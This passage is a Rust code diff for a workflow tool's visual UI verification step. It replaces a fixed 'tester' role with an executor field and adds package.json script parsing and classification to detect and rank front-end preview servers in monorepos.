@@ -48,8 +48,16 @@ use crate::error::{Result, WorkflowError};
 use crate::governance::shipped_catalog;
 use crate::service::Workflows;
 
-/// Workflow role that owns visual UI verification (never a provider).
+/// Executor that runs deterministic/headless visual UI verification (never a model role).
+pub const VISUAL_VERIFY_EXECUTOR: &str = "tamma";
+
+/// Legacy role constant retained for backward-compatible callers/fixtures; deterministic visual
+/// verification runs under [`VISUAL_VERIFY_EXECUTOR`] with no model role.
 pub const VISUAL_VERIFY_ROLE: &str = "tester";
+
+fn default_visual_verify_executor() -> String {
+    VISUAL_VERIFY_EXECUTOR.to_owned()
+}
 
 /// Governance action id for the visual verify step (provisional browser automation level).
 pub const ACTION_VISUAL_VERIFY: &str = "agent-action:visual-verify";
@@ -131,6 +139,7 @@ const UI_PACKAGES: &[&str] = &[
     "react",
     "react-dom",
     "vue",
+    "@vue/cli-service",
     "svelte",
     "@sveltejs/kit",
     "next",
@@ -151,6 +160,8 @@ const UI_MARKER_FILES: &[&str] = &[
     "index.html",
     "public/index.html",
     "src/index.html",
+    "dist/index.html",
+    "build/index.html",
     "vite.config.ts",
     "vite.config.js",
     "vite.config.mjs",
@@ -164,6 +175,9 @@ const UI_MARKER_FILES: &[&str] = &[
     "astro.config.mjs",
     "astro.config.ts",
     "angular.json",
+    "vue.config.js",
+    "vue.config.cjs",
+    "vue.config.mjs",
     "webpack.config.js",
     "src-tauri/tauri.conf.json",
     "electron.vite.config.ts",
@@ -177,23 +191,29 @@ pub fn detect_project_ui(repo: &Path) -> UiDetection {
     let mut signals = Vec::new();
     inspect_ui_dir(repo, "", &mut signals);
 
-    // Bounded shallow check for common monorepo UI folders (apps/*, web, frontend, client, ui).
+    // Bounded shallow check for common monorepo UI folders (apps/*, packages/*, web, frontend, client, ui).
     for sub in ["web", "frontend", "client", "ui"] {
         let dir = repo.join(sub);
         if dir.is_dir() {
             inspect_ui_dir(&dir, sub, &mut signals);
         }
     }
-    let apps_dir = repo.join("apps");
-    if let Ok(entries) = std::fs::read_dir(&apps_dir) {
-        let mut names: Vec<String> = entries
-            .flatten()
-            .filter(|e| e.file_type().is_ok_and(|t| t.is_dir()))
-            .map(|e| e.file_name().to_string_lossy().into_owned())
-            .collect();
-        names.sort();
-        for name in names.into_iter().take(16) {
-            inspect_ui_dir(&apps_dir.join(&name), &format!("apps/{name}"), &mut signals);
+    for container in ["apps", "packages"] {
+        let container_dir = repo.join(container);
+        if let Ok(entries) = std::fs::read_dir(&container_dir) {
+            let mut names: Vec<String> = entries
+                .flatten()
+                .filter(|e| e.file_type().is_ok_and(|t| t.is_dir()))
+                .map(|e| e.file_name().to_string_lossy().into_owned())
+                .collect();
+            names.sort();
+            for name in names.into_iter().take(16) {
+                inspect_ui_dir(
+                    &container_dir.join(&name),
+                    &format!("{container}/{name}"),
+                    &mut signals,
+                );
+            }
         }
     }
 
@@ -227,18 +247,6 @@ fn inspect_ui_dir(dir: &Path, prefix: &str, signals: &mut Vec<String>) {
                             signals.push(format!("{}:{ui_pkg}", label("package.json")));
                             return;
                         }
-                    }
-                }
-            }
-            if let Some(scripts) = pkg["scripts"].as_object() {
-                for script in ["dev", "preview"] {
-                    if scripts
-                        .get(script)
-                        .and_then(Value::as_str)
-                        .is_some_and(|s| !s.trim().is_empty())
-                    {
-                        signals.push(format!("{}:scripts.{script}", label("package.json")));
-                        return;
                     }
                 }
             }
@@ -632,8 +640,13 @@ pub struct VisualVerifyResult {
     /// Audit trail of every accepted finding (who accepted, which finding, and why).
     #[serde(default)]
     pub acceptances: Vec<VisualFindingAcceptance>,
-    /// Always `"tester"`, never a provider name.
-    pub role: String,
+    /// Executor that ran the check (`"tamma"` for deterministic/headless and skipped checks).
+    #[serde(default = "default_visual_verify_executor")]
+    pub executor: String,
+    /// Model role only when a model turn actually ran visual verification (`None` for
+    /// deterministic/headless or skipped checks).
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub role: Option<String>,
     pub backend: String,
     pub headless: bool,
     #[serde(default, skip_serializing_if = "Option::is_none")]
@@ -661,7 +674,8 @@ impl VisualVerifyResult {
             accepted_by: None,
             accepted_reason: None,
             acceptances: Vec::new(),
-            role: VISUAL_VERIFY_ROLE.to_owned(),
+            executor: VISUAL_VERIFY_EXECUTOR.to_owned(),
+            role: None,
             backend: BackendKind::HeadlessChromium.as_str().to_owned(),
             headless: true,
             url: None,
@@ -823,10 +837,13 @@ pub fn format_review_brief(result: &VisualVerifyResult) -> String {
 }
 
 fn format_check_results(result: &VisualVerifyResult) -> String {
+    let who = match result.role.as_deref().filter(|s| !s.is_empty()) {
+        Some(role) => format!("role: {role}"),
+        None => format!("executor: {}", result.executor),
+    };
     if result.skipped {
         return format!(
-            "Visual UI verification (role: {}): {}",
-            result.role,
+            "Visual UI verification ({who}): {}",
             if result.summary.is_empty() {
                 format!(
                     "Screen checks skipped: {}",
@@ -845,8 +862,7 @@ fn format_check_results(result: &VisualVerifyResult) -> String {
         "FAILED (blocking findings — blocks completion unless fixed or accepted by the user)"
     };
     let mut lines = vec![format!(
-        "Visual UI verification (role: {}, background {}): {} — layout={}, console_errors={}, broken_links={}, broken_images={}, interactions={}, contrast={}, screenshots={}.",
-        result.role,
+        "Visual UI verification ({who}, background {}): {} — layout={}, console_errors={}, broken_links={}, broken_images={}, interactions={}, contrast={}, screenshots={}.",
         result.backend,
         verdict,
         if result.checks.layout.passed { "pass" } else { "fail" },
@@ -884,7 +900,10 @@ fn format_check_results(result: &VisualVerifyResult) -> String {
             .iter()
             .map(|s| s.artifact_rel_path.as_str())
             .collect();
-        lines.push(format!("Saved screenshots: {}", refs.join(", ")));
+        lines.push(format!(
+            "Saved screenshots (Tamma run artifacts outside the git worktree; do not read them with project file tools): {}",
+            refs.join(", ")
+        ));
     }
     lines.join("\n")
 }
@@ -923,14 +942,18 @@ pub fn completion_blocker(wf: &WorkflowRow) -> Option<Value> {
             preview.join("; ")
         )
     };
-    Some(json!({
+    let mut blocker = json!({
         "kind": "visual_verify",
         "stage_id": "visual_verify",
-        "role": out["role"].as_str().unwrap_or(VISUAL_VERIFY_ROLE),
+        "executor": out["executor"].as_str().unwrap_or(VISUAL_VERIFY_EXECUTOR),
         "blocks_completion": true,
         "finding_count": blocking_findings.len(),
         "reason": reason,
-    }))
+    });
+    if let Some(role) = out["role"].as_str().filter(|s| !s.is_empty()) {
+        blocker["role"] = json!(role);
+    }
+    Some(blocker)
 }
 
 /// True when the workflow's visual UI check failed with unaccepted blocking findings.
@@ -1253,6 +1276,2570 @@ fn find_static_index_dir(inspect_root: Option<&Path>) -> Option<PathBuf> {
     .find(|candidate| candidate.starts_with(&root) && candidate.join("index.html").is_file())
 }
 
+/// One auto-detected `package.json` preview server candidate.
+#[derive(Debug, Clone, PartialEq, Eq)]
+struct DetectedPreviewCandidate {
+    script: String,
+    body: String,
+    argv: Vec<String>,
+}
+
+/// Classification of a `package.json` script body for auto-detected preview startup.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum PreviewScriptClass {
+    /// Non-serving placeholder, version check, test/lint runner, or build-only compiler watcher.
+    Disqualified,
+    /// Direct server or dev-server script (preferred over watchers).
+    Server {
+        requires_build: bool,
+        /// True when the script runs a front-end UI framework dev/preview server (e.g. `vite`,
+        /// `next`, `nuxt`, `astro`, `svelte-kit`, `vue-cli-service serve`, `ng serve`,
+        /// `webpack serve`, `parcel`, `react-scripts start`). When no `dist/` build exists, UI
+        /// framework dev servers outrank a generic `start` script (which may only be an API).
+        is_ui_framework_server: bool,
+    },
+    /// Watcher-wrapped script (e.g. `nodemon`, `tsx watch`, `node --watch`) ranked after direct
+    /// `start`/`preview` servers.
+    Watcher,
+}
+
+/// Package manager executable name for `root`, using `.cmd` shims on Windows (matching
+/// `tamma-threads::config::commands::node_manager`).
+fn node_package_manager(root: &Path, is_windows: bool) -> &'static str {
+    if root.join("pnpm-lock.yaml").is_file() {
+        if is_windows {
+            "pnpm.cmd"
+        } else {
+            "pnpm"
+        }
+    } else if root.join("yarn.lock").is_file() {
+        if is_windows {
+            "yarn.cmd"
+        } else {
+            "yarn"
+        }
+    } else if root.join("bun.lock").is_file() || root.join("bun.lockb").is_file() {
+        "bun"
+    } else if is_windows {
+        "npm.cmd"
+    } else {
+        "npm"
+    }
+}
+
+/// Splits a shell script body into top-level command segments on `&&`, `&` (background), `||`,
+/// `;`, or `|` while respecting single and double quotes and shell FD redirections (`2>&1`).
+fn split_script_segments(body: &str) -> Vec<String> {
+    let mut segments = Vec::new();
+    let mut current = String::new();
+    let mut chars = body.chars().peekable();
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut escaped = false;
+
+    while let Some(ch) = chars.next() {
+        if escaped {
+            current.push(ch);
+            escaped = false;
+            continue;
+        }
+        if ch == '\\' && !in_single {
+            escaped = true;
+            current.push(ch);
+            continue;
+        }
+        if ch == '\'' && !in_double {
+            in_single = !in_single;
+            current.push(ch);
+            continue;
+        }
+        if ch == '"' && !in_single {
+            in_double = !in_double;
+            current.push(ch);
+            continue;
+        }
+        if !in_single && !in_double {
+            match ch {
+                ';' => {
+                    let trimmed = current.trim();
+                    if !trimmed.is_empty() {
+                        segments.push(trimmed.to_owned());
+                    }
+                    current.clear();
+                    continue;
+                }
+                '&' => {
+                    if chars.peek() == Some(&'&') {
+                        chars.next();
+                        let trimmed = current.trim();
+                        if !trimmed.is_empty() {
+                            segments.push(trimmed.to_owned());
+                        }
+                        current.clear();
+                        continue;
+                    }
+                    let prev_is_redir = current.ends_with('>') || current.ends_with('<');
+                    let next_is_redir = chars.peek() == Some(&'>');
+                    if !prev_is_redir && !next_is_redir {
+                        let trimmed = current.trim();
+                        if !trimmed.is_empty() {
+                            segments.push(trimmed.to_owned());
+                        }
+                        current.clear();
+                        continue;
+                    }
+                }
+                '|' => {
+                    if chars.peek() == Some(&'|') {
+                        chars.next();
+                    }
+                    let trimmed = current.trim();
+                    if !trimmed.is_empty() {
+                        segments.push(trimmed.to_owned());
+                    }
+                    current.clear();
+                    continue;
+                }
+                _ => {}
+            }
+        }
+        current.push(ch);
+    }
+    let trimmed = current.trim();
+    if !trimmed.is_empty() {
+        segments.push(trimmed.to_owned());
+    }
+    segments
+}
+
+/// One parsed command segment, preserving the original program token (e.g. `./bin/dev.sh`),
+/// any env files referenced by a leading `dotenv` wrapper, and any inline shell commands passed
+/// via `npx -c <cmd>` / `npm exec -c <cmd>`.
+#[derive(Debug, Clone, PartialEq, Eq)]
+struct ParsedSegment {
+    /// Lowercased basename without Windows launcher suffix (e.g. `"node"`, `"dev.sh"`).
+    prog: String,
+    /// Original program word as written in the script (e.g. `"./bin/dev.sh"`, `"./tools/serve.js"`).
+    raw_prog: String,
+    args: Vec<String>,
+    /// Env files loaded by `dotenv` / `dotenv-cli` wrappers in this segment (`".env"` by default,
+    /// or every `-e <file>` target).
+    dotenv_files: Vec<String>,
+    /// Extra shell command strings unwrapped from flags like `npx -c ./x.sh`.
+    extra_commands: Vec<String>,
+}
+
+/// Extracts a [`ParsedSegment`] from one command segment string.
+fn parse_segment_command(segment: &str) -> Option<ParsedSegment> {
+    let words: Vec<String> = shlex::split(segment)
+        .unwrap_or_else(|| segment.split_whitespace().map(str::to_owned).collect());
+    parse_segment_words(&words)
+}
+
+/// Extracts a [`ParsedSegment`] from tokenized words, skipping leading `KEY=VAL` assignments and
+/// transparent wrappers (`env`, `cross-env`, `dotenv`, `exec`, `nohup`, `corepack`, `npx`,
+/// `pnpx`, `bunx`, `npm exec`/`npm x`, `pnpm exec`, `yarn exec`, `bun x`).
+fn parse_segment_words(words: &[String]) -> Option<ParsedSegment> {
+    let mut idx = 0;
+    let mut dotenv_files = Vec::new();
+    let mut extra_commands = Vec::new();
+    while idx < words.len() {
+        let w = words[idx].as_str();
+        // Leading `KEY=VALUE` env assignment.
+        if w.contains('=')
+            && !w.starts_with('=')
+            && w.split('=').next().is_some_and(|k| {
+                !k.is_empty() && k.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+            })
+        {
+            idx += 1;
+            continue;
+        }
+        let prog = tamma_core::check_definitions::program_name(w);
+        match prog.as_str() {
+            "env" | "cross-env" | "nohup" => {
+                idx += 1;
+                while idx < words.len() && words[idx].starts_with('-') {
+                    if words[idx] == "--" {
+                        idx += 1;
+                        break;
+                    }
+                    idx += 1;
+                }
+                continue;
+            }
+            "exec" => {
+                idx += 1;
+                while idx < words.len() && words[idx].starts_with('-') {
+                    let arg = words[idx].as_str();
+                    if arg == "--" {
+                        idx += 1;
+                        break;
+                    }
+                    if arg == "-a" {
+                        idx += 2;
+                        continue;
+                    }
+                    idx += 1;
+                }
+                continue;
+            }
+            "corepack" => {
+                // `corepack pnpm ...`, `corepack yarn ...`, `corepack npm ...`
+                if words
+                    .get(idx + 1)
+                    .is_some_and(|next| !next.starts_with('-'))
+                {
+                    idx += 1;
+                    continue;
+                }
+                return Some(ParsedSegment {
+                    prog,
+                    raw_prog: w.to_owned(),
+                    args: words[idx + 1..].to_vec(),
+                    dotenv_files,
+                    extra_commands,
+                });
+            }
+            "dotenv" => {
+                idx += 1;
+                let mut explicit_env = false;
+                while idx < words.len() {
+                    let arg = words[idx].as_str();
+                    if arg == "--" {
+                        idx += 1;
+                        break;
+                    }
+                    if arg == "-e" || arg == "--env" {
+                        if let Some(file) = words.get(idx + 1) {
+                            dotenv_files.push(file.clone());
+                            explicit_env = true;
+                        }
+                        idx += 2;
+                        continue;
+                    }
+                    if let Some(file) = arg
+                        .strip_prefix("-e=")
+                        .or_else(|| arg.strip_prefix("--env="))
+                    {
+                        if !file.is_empty() {
+                            dotenv_files.push(file.to_owned());
+                            explicit_env = true;
+                        }
+                        idx += 1;
+                        continue;
+                    }
+                    if matches!(arg, "-v" | "-p" | "-c") {
+                        idx += 2;
+                        continue;
+                    }
+                    if arg.starts_with('-') {
+                        idx += 1;
+                        continue;
+                    }
+                    break;
+                }
+                if !explicit_env {
+                    dotenv_files.push(".env".to_owned());
+                }
+                continue;
+            }
+            "npx" | "pnpx" | "bunx" => {
+                idx += 1;
+                while idx < words.len() && words[idx].starts_with('-') {
+                    let arg = words[idx].as_str();
+                    if arg == "--" {
+                        idx += 1;
+                        break;
+                    }
+                    if arg == "-c" || arg == "--call" {
+                        if let Some(cmd) = words.get(idx + 1) {
+                            extra_commands.push(cmd.clone());
+                        }
+                        idx += 2;
+                        continue;
+                    }
+                    if let Some(cmd) = arg
+                        .strip_prefix("-c=")
+                        .or_else(|| arg.strip_prefix("--call="))
+                    {
+                        if !cmd.is_empty() {
+                            extra_commands.push(cmd.to_owned());
+                        }
+                        idx += 1;
+                        continue;
+                    }
+                    if matches!(arg, "-p" | "--package") {
+                        idx += 2;
+                        continue;
+                    }
+                    idx += 1;
+                }
+                continue;
+            }
+            "pnpm" | "yarn" | "npm" | "bun"
+                if matches!(words.get(idx + 1).map(String::as_str), Some("exec" | "x")) =>
+            {
+                idx += 2;
+                while idx < words.len() && words[idx].starts_with('-') {
+                    let arg = words[idx].as_str();
+                    if arg == "--" {
+                        idx += 1;
+                        break;
+                    }
+                    if arg == "-c" || arg == "--call" {
+                        if let Some(cmd) = words.get(idx + 1) {
+                            extra_commands.push(cmd.clone());
+                        }
+                        idx += 2;
+                        continue;
+                    }
+                    if let Some(cmd) = arg
+                        .strip_prefix("-c=")
+                        .or_else(|| arg.strip_prefix("--call="))
+                    {
+                        if !cmd.is_empty() {
+                            extra_commands.push(cmd.to_owned());
+                        }
+                        idx += 1;
+                        continue;
+                    }
+                    if matches!(arg, "-p" | "--package") {
+                        idx += 2;
+                        continue;
+                    }
+                    idx += 1;
+                }
+                continue;
+            }
+            _ => {
+                return Some(ParsedSegment {
+                    prog,
+                    raw_prog: w.to_owned(),
+                    args: words[idx + 1..].to_vec(),
+                    dotenv_files,
+                    extra_commands,
+                });
+            }
+        }
+    }
+    if !dotenv_files.is_empty() || !extra_commands.is_empty() {
+        return Some(ParsedSegment {
+            prog: String::new(),
+            raw_prog: String::new(),
+            args: Vec::new(),
+            dotenv_files,
+            extra_commands,
+        });
+    }
+    None
+}
+
+/// Extracts the first positional subcommand from `args`, skipping leading options and any
+/// option values (e.g. `webpack --mode development serve` -> `Some("serve")`).
+fn extract_subcommand<'a>(args: &'a [String], known_subcommands: &[&str]) -> Option<&'a str> {
+    let mut i = 0;
+    while i < args.len() {
+        let tok = args[i].as_str();
+        if tok == "--" {
+            return args.get(i + 1).map(String::as_str);
+        }
+        if tok.starts_with('-') {
+            if tok.contains('=') {
+                i += 1;
+                continue;
+            }
+            // If the next token is not a flag and is not itself a known subcommand of this tool,
+            // treat it as this flag's value (e.g. `--mode development`, `-c webpack.dev.js`).
+            if let Some(next) = args.get(i + 1).map(String::as_str) {
+                if !next.starts_with('-') && !known_subcommands.contains(&next) {
+                    i += 2;
+                    continue;
+                }
+            }
+            i += 1;
+            continue;
+        }
+        return Some(tok);
+    }
+    None
+}
+
+fn classify_segment(prog: &str, args: &[String]) -> PreviewScriptClass {
+    let has_watch_flag = args.iter().any(|a| {
+        matches!(a.as_str(), "--watch" | "-w" | "--watch-path") || a.starts_with("--watch=")
+    });
+
+    // Placeholders, no-ops, linters, typecheckers, test runners, and pure build/asset watchers.
+    const DISQUALIFIED_TOOLS: &[&str] = &[
+        "echo",
+        "printf",
+        "true",
+        "false",
+        "exit",
+        ":",
+        "tsc",
+        "vue-tsc",
+        "svelte-check",
+        "eslint",
+        "prettier",
+        "biome",
+        "oxlint",
+        "stylelint",
+        "standard",
+        "xo",
+        "jest",
+        "vitest",
+        "mocha",
+        "ava",
+        "tap",
+        "playwright",
+        "cypress",
+        "pyright",
+        "mypy",
+        "rollup",
+        "tailwindcss",
+        "sass",
+        "node-sass",
+        "postcss",
+        "lessc",
+        "stylus",
+        "babel",
+        "swc",
+        "tsup",
+        "unbuild",
+        "tsdown",
+        "microbundle",
+        "pkgroll",
+        "rimraf",
+        "del-cli",
+        "mkdirp",
+        "cpy",
+        "shx",
+        "copyfiles",
+        "ncp",
+    ];
+    if DISQUALIFIED_TOOLS.contains(&prog) {
+        return PreviewScriptClass::Disqualified;
+    }
+
+    match prog {
+        "esbuild" => {
+            let serves = args.iter().any(|a| {
+                a == "--serve" || a.starts_with("--serve=") || a.starts_with("--servedir")
+            });
+            if serves {
+                PreviewScriptClass::Server {
+                    requires_build: false,
+                    is_ui_framework_server: true,
+                }
+            } else {
+                PreviewScriptClass::Disqualified
+            }
+        }
+        "webpack-dev-server" => PreviewScriptClass::Server {
+            requires_build: false,
+            is_ui_framework_server: true,
+        },
+        "webpack" => {
+            let sub = extract_subcommand(
+                args,
+                &[
+                    "serve",
+                    "s",
+                    "build",
+                    "bundle",
+                    "b",
+                    "watch",
+                    "w",
+                    "info",
+                    "configtest",
+                    "init",
+                    "version",
+                    "help",
+                ],
+            );
+            if matches!(sub, Some("serve" | "s")) {
+                PreviewScriptClass::Server {
+                    requires_build: false,
+                    is_ui_framework_server: true,
+                }
+            } else {
+                PreviewScriptClass::Disqualified
+            }
+        }
+        "vite" => match extract_subcommand(args, &["dev", "serve", "build", "optimize", "preview"])
+        {
+            Some("build" | "optimize") => PreviewScriptClass::Disqualified,
+            Some("preview") => PreviewScriptClass::Server {
+                requires_build: true,
+                is_ui_framework_server: true,
+            },
+            _ => PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            },
+        },
+        "next" => match extract_subcommand(
+            args,
+            &[
+                "dev",
+                "start",
+                "build",
+                "lint",
+                "export",
+                "typegen",
+                "telemetry",
+                "info",
+            ],
+        ) {
+            Some("build" | "lint" | "export" | "typegen" | "telemetry" | "info") => {
+                PreviewScriptClass::Disqualified
+            }
+            _ => PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            },
+        },
+        "nuxt" | "nuxi" => match extract_subcommand(
+            args,
+            &[
+                "dev",
+                "preview",
+                "start",
+                "build",
+                "generate",
+                "prepare",
+                "typecheck",
+                "cleanup",
+                "analyze",
+            ],
+        ) {
+            Some("build" | "generate" | "prepare" | "typecheck" | "cleanup" | "analyze") => {
+                PreviewScriptClass::Disqualified
+            }
+            Some("preview") => PreviewScriptClass::Server {
+                requires_build: true,
+                is_ui_framework_server: true,
+            },
+            _ => PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            },
+        },
+        "astro" => match extract_subcommand(
+            args,
+            &[
+                "dev",
+                "preview",
+                "build",
+                "check",
+                "sync",
+                "telemetry",
+                "info",
+            ],
+        ) {
+            Some("build" | "check" | "sync" | "telemetry" | "info") => {
+                PreviewScriptClass::Disqualified
+            }
+            Some("preview") => PreviewScriptClass::Server {
+                requires_build: true,
+                is_ui_framework_server: true,
+            },
+            _ => PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            },
+        },
+        "svelte-kit" => match extract_subcommand(args, &["dev", "preview", "sync", "build"]) {
+            Some("sync" | "build") => PreviewScriptClass::Disqualified,
+            Some("preview") => PreviewScriptClass::Server {
+                requires_build: true,
+                is_ui_framework_server: true,
+            },
+            _ => PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            },
+        },
+        "vue-cli-service" => {
+            match extract_subcommand(args, &["serve", "build", "inspect", "lint", "test:unit"]) {
+                Some("serve") => PreviewScriptClass::Server {
+                    requires_build: false,
+                    is_ui_framework_server: true,
+                },
+                _ => PreviewScriptClass::Disqualified,
+            }
+        }
+        "parcel" => match extract_subcommand(args, &["serve", "build", "watch"]) {
+            Some("build" | "watch") => PreviewScriptClass::Disqualified,
+            _ => PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            },
+        },
+        "ng" => match extract_subcommand(args, &["serve", "s", "build", "test", "lint"]) {
+            Some("serve" | "s") => PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            },
+            _ => PreviewScriptClass::Disqualified,
+        },
+        "react-scripts" => match extract_subcommand(args, &["start", "build", "test", "eject"]) {
+            Some("start") => PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            },
+            _ => PreviewScriptClass::Disqualified,
+        },
+        "remix" | "react-router" => {
+            match extract_subcommand(args, &["dev", "serve", "build", "routes", "typegen"]) {
+                Some("build" | "routes" | "typegen") => PreviewScriptClass::Disqualified,
+                _ => PreviewScriptClass::Server {
+                    requires_build: false,
+                    is_ui_framework_server: true,
+                },
+            }
+        }
+        "gatsby" => match extract_subcommand(args, &["develop", "serve", "build", "clean"]) {
+            Some("develop" | "serve") => PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            },
+            _ => PreviewScriptClass::Disqualified,
+        },
+        "storybook" | "start-storybook" => {
+            match extract_subcommand(args, &["dev", "build", "init"]) {
+                Some("build" | "init") => PreviewScriptClass::Disqualified,
+                _ => PreviewScriptClass::Server {
+                    requires_build: false,
+                    is_ui_framework_server: true,
+                },
+            }
+        }
+        "node" | "bun" | "deno" | "python" | "python3" => {
+            if args.is_empty() {
+                return PreviewScriptClass::Disqualified;
+            }
+            // Only inspect runtime flags before the first positional script argument (or `-c`/`-e`
+            // inline code) so script flags like `node server.js -v` or `python3 -c "<server>"` /
+            // `node -c ...` are not misclassified as non-serving version/check invocations.
+            let mut non_serving_flag = false;
+            for arg in args {
+                if arg == "--" {
+                    break;
+                }
+                if !arg.starts_with('-') {
+                    break;
+                }
+                if matches!(arg.as_str(), "-c" | "-e" | "--eval" | "-m") {
+                    break;
+                }
+                if matches!(
+                    arg.as_str(),
+                    "--version" | "-v" | "-V" | "--help" | "-h" | "--test" | "--check"
+                ) {
+                    non_serving_flag = true;
+                    break;
+                }
+            }
+            if non_serving_flag {
+                return PreviewScriptClass::Disqualified;
+            }
+            if has_watch_flag || args.iter().any(|a| a == "--hot") {
+                PreviewScriptClass::Watcher
+            } else {
+                PreviewScriptClass::Server {
+                    requires_build: false,
+                    is_ui_framework_server: false,
+                }
+            }
+        }
+        "tsx" | "ts-node" => {
+            let sub = extract_subcommand(args, &["watch"]);
+            if matches!(sub, Some("watch")) || has_watch_flag {
+                PreviewScriptClass::Watcher
+            } else if sub.is_none() {
+                PreviewScriptClass::Disqualified
+            } else {
+                PreviewScriptClass::Server {
+                    requires_build: false,
+                    is_ui_framework_server: false,
+                }
+            }
+        }
+        "nodemon" => {
+            // If `nodemon --exec "..."` wraps a disqualified tool (e.g. `tsc`), disqualify it.
+            if let Some(pos) = args
+                .iter()
+                .position(|a| a == "--exec" || a == "-x")
+                .and_then(|i| args.get(i + 1))
+            {
+                if classify_preview_script(pos) == PreviewScriptClass::Disqualified {
+                    return PreviewScriptClass::Disqualified;
+                }
+            }
+            PreviewScriptClass::Watcher
+        }
+        "ts-node-dev" | "chokidar" | "onchange" | "watchexec" | "concurrently" | "npm-run-all"
+        | "run-p" | "run-s" => PreviewScriptClass::Watcher,
+        _ => {
+            if has_watch_flag {
+                PreviewScriptClass::Watcher
+            } else {
+                PreviewScriptClass::Server {
+                    requires_build: false,
+                    is_ui_framework_server: false,
+                }
+            }
+        }
+    }
+}
+
+/// Glob matcher for `npm-run-all` / `run-p` / `run-s` / `concurrently npm:` script patterns
+/// (`*` matches characters other than `:`; `**` matches any characters including `:`).
+fn glob_match_script(pattern: &str, text: &str) -> bool {
+    if !pattern.contains('*') {
+        return pattern == text;
+    }
+    fn rec(p: &[u8], t: &[u8]) -> bool {
+        if p.is_empty() {
+            return t.is_empty();
+        }
+        if p.starts_with(b"**") {
+            let rest = &p[2..];
+            for i in 0..=t.len() {
+                if rec(rest, &t[i..]) {
+                    return true;
+                }
+            }
+            return false;
+        }
+        if p[0] == b'*' {
+            let rest = &p[1..];
+            for i in 0..=t.len() {
+                if i > 0 && t[i - 1] == b':' {
+                    break;
+                }
+                if rec(rest, &t[i..]) {
+                    return true;
+                }
+            }
+            return false;
+        }
+        !t.is_empty() && p[0] == t[0] && rec(&p[1..], &t[1..])
+    }
+    rec(pattern.as_bytes(), text.as_bytes())
+}
+
+/// Extracts command strings from `concurrently` arguments, skipping flags and flag values.
+fn extract_concurrently_commands(args: &[String]) -> Vec<String> {
+    const VALUE_FLAGS: &[&str] = &[
+        "-n",
+        "--names",
+        "-c",
+        "--prefix-colors",
+        "-p",
+        "--prefix",
+        "-t",
+        "--timestamp-format",
+        "-m",
+        "--max-processes",
+        "-l",
+        "--prefix-length",
+        "--restart-tries",
+        "--restart-after",
+        "--default-input-target",
+        "-s",
+        "--success",
+        "--cwd",
+        "--hide",
+        "--kill-signal",
+        "--name-separator",
+    ];
+    let mut cmds = Vec::new();
+    let mut i = 0;
+    let mut after_double_dash = false;
+    while i < args.len() {
+        let tok = args[i].as_str();
+        if !after_double_dash && tok == "--" {
+            after_double_dash = true;
+            i += 1;
+            continue;
+        }
+        if !after_double_dash && tok.starts_with('-') {
+            if tok.contains('=') {
+                i += 1;
+                continue;
+            }
+            if VALUE_FLAGS.contains(&tok) {
+                i += 2;
+                continue;
+            }
+            i += 1;
+            continue;
+        }
+        if !tok.trim().is_empty() {
+            cmds.push(tok.to_owned());
+        }
+        i += 1;
+    }
+    cmds
+}
+
+/// Extracts `(patterns, npm_path_override)` from `npm-run-all`, `run-p`, or `run-s` arguments.
+fn extract_npm_run_all_args(args: &[String]) -> (Vec<String>, Option<String>) {
+    let mut patterns = Vec::new();
+    let mut npm_path = None;
+    let mut i = 0;
+    while i < args.len() {
+        let tok = args[i].as_str();
+        if tok == "--" {
+            break;
+        }
+        if tok == "--npm-path" {
+            if let Some(p) = args.get(i + 1) {
+                npm_path = Some(p.clone());
+            }
+            i += 2;
+            continue;
+        }
+        if let Some(p) = tok.strip_prefix("--npm-path=") {
+            if !p.is_empty() {
+                npm_path = Some(p.to_owned());
+            }
+            i += 1;
+            continue;
+        }
+        if tok.starts_with('-') {
+            if tok.contains('=') {
+                i += 1;
+                continue;
+            }
+            if tok == "--max-parallel" {
+                i += 2;
+                continue;
+            }
+            i += 1;
+            continue;
+        }
+        // `npm-run-all` allows passing args inside a quoted pattern like `"dev:web -- --port 3000"`.
+        let name_part = tok.split_whitespace().next().unwrap_or("");
+        if !name_part.is_empty() {
+            patterns.push(name_part.to_owned());
+        }
+        i += 1;
+    }
+    (patterns, npm_path)
+}
+
+fn read_pkg_scripts(dir: &Path) -> Option<serde_json::Map<String, Value>> {
+    std::fs::read(dir.join("package.json"))
+        .ok()
+        .and_then(|b| serde_json::from_slice::<Value>(&b).ok())
+        .and_then(|v| v.get("scripts").and_then(Value::as_object).cloned())
+}
+
+fn read_pkg_name(dir: &Path) -> Option<String> {
+    std::fs::read(dir.join("package.json"))
+        .ok()
+        .and_then(|b| serde_json::from_slice::<Value>(&b).ok())
+        .and_then(|v| v.get("name").and_then(Value::as_str).map(str::to_owned))
+}
+
+/// Enumerates workspace package directories under `base_dir` (strictly inside `root`), reading
+/// `pnpm-workspace.yaml`, `package.json` `workspaces`, `lerna.json` `packages`, plus shallow
+/// common monorepo folders (`apps/*`, `packages/*`, `services/*`, direct children).
+fn enumerate_workspace_dirs(root: &Path, base_dir: &Path) -> Vec<PathBuf> {
+    let mut raw_dirs: Vec<PathBuf> = Vec::new();
+    let push_glob_or_dir = |pattern: &str, out: &mut Vec<PathBuf>| {
+        let pat = pattern
+            .trim()
+            .trim_start_matches("./")
+            .trim_end_matches('/');
+        if pat.is_empty() || pat.starts_with('!') {
+            return;
+        }
+        if let Some(prefix) = pat.strip_suffix("/*").or_else(|| pat.strip_suffix("/**")) {
+            let parent = base_dir.join(prefix);
+            if let Ok(entries) = std::fs::read_dir(parent) {
+                for entry in entries.flatten().take(64) {
+                    if entry.file_type().is_ok_and(|t| t.is_dir()) {
+                        out.push(entry.path());
+                    }
+                }
+            }
